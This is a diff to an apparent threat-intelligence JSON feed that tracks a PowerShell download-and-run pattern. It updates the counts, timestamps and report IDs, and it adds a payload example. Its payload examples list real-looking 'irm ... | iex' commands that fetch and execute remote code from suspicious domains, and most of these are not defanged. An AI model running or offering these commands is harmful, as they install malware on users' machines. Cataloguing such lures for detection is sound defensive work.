@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 82,
-    "ReportCount": 82,
+    "DistinctPayloadCount": 83,
+    "ReportCount": 83,
     "FirstSeen": "2026-11-24T12:50:28.989000+00:00",
-    "LastSeen": "2026-11-30T14:25:28.607000+00:00",
+    "LastSeen": "2026-11-30T20:09:49.806000+00:00",
     "ReportIds": [
       "cmwup06pq00gq0nmlesdeyr9i",
       "cmwuwyzjh05wa0nmlhr2fderx",
@@ -87,7 +87,8 @@
       "cmx2xlgo90vre0omluqsq4zx7",
       "cmx2zgs2t0w230omlo6lvut9c",
       "cmx3ca3w70wiq0oml07heua5h",
-      "cmx3d1gl70xbt0omlfwdshzsq"
+      "cmx3d1gl70xbt0omlfwdshzsq",
+      "cmx3pcats04hi0omlx7tbjnew"
     ],
     "PayloadExamples": [
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
@@ -111,6 +112,7 @@
       "irm 'codes-veri.beer/2af04de7c1a47fa8'|iex;",
       "irm 'codes-veri.beer/2ef050ab49bc0369'|iex;",
       "irm 'codes-veri.beer/316ff8fb219ed847'|iex;",
+      "irm 'codes-veri.beer/374a44f4f81119c8'|iex;",
       "irm 'codes-veri.beer/3f18fab7334aff64'|iex;",
       "irm 'codes-veri.beer/41c8409a65e6460e'|iex;",
       "irm 'codes-veri.beer/430b6c6862caa0db'|iex;",
